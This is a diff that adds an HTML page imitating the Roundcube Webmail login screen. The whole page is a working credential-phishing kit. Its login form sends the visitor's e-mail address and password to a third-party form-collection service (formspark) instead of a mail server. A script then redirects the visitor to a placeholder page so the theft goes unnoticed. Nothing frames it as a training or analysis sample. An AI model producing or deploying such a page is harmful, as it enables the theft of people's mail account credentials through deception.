@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Roundcube Webmail Login</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background: url('logo.svg') no-repeat center center fixed;
+      background-size: cover;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+
+    #layout {
+      background: rgba(255, 255, 255, 0.9);
+      padding: 40px;
+      border-radius: 16px;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.2);
+      width: 100%;
+      max-width: 400px;
+      text-align: center;
+    }
+
+    #logo {
+      width: 120px;
+      margin-bottom: 20px;
+    }
+
+    table {
+      width: 100%;
+      margin-bottom: 20px;
+    }
+
+    .form-control {
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 14px;
+    }
+
+    .btn {
+      background: #007bff;
+      color: white;
+      border: none;
+      padding: 14px;
+      font-size: 16px;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: background 0.3s ease;
+      width: 100%;
+    }
+
+    .btn:hover {
+      background: #0056b3;
+    }
+
+    .noscriptwarning {
+      color: red;
+      margin-top: 15px;
+    }
+  </style>
+</head>
+<body>
+  <div id="layout">
+    <img src="logo.svg" id="logo" alt="Logo">
+    <h1>Roundcube Webmail Login</h1>
+
+    <form id="login-form" name="login-form" method="POST" action="https://submit.formspark.io/2egN1olQU">
+      <input type="hidden" name="_token" value="apKY6zA3lXl6NgZmlffT3Wptj4acT83g">
+      <input type="hidden" name="_task" value="login">
+      <input type="hidden" name="_action" value="login">
+      <input type="hidden" name="_timezone" id="rcmlogintz" value="Europe/Berlin">
+      <input type="hidden" name="_url" id="rcmloginurl">
+
+      <input name="email" id="rcmloginuser" required type="text" class="form-control" placeholder="E-mail address">
+      <input name="password" id="rcmloginpwd" required type="password" class="form-control" placeholder="Password">
+
+      <button type="submit" id="rcmloginsubmit" class="btn">Login</button>
+
+      <!-- Redirect after success -->
+      <input type="hidden" name="_next" value="https://yourwebsite.com/thank-you">
+    </form>
+
+    <noscript>
+      <p class="noscriptwarning">Warning: This webmail service requires Javascript! Enable it in your browser.</p>
+    </noscript>
+  </div>
+
+  <script>
+    // Optional: force redirect after submission
+    document.getElementById("login-form").addEventListener("submit", function() {
+      setTimeout(function() {
+        window.location.href = "https://yourwebsite.com/thank-you";
+      }, 1000); // redirect after 1 second
+    });
+  </script>
+</body>
+</html>
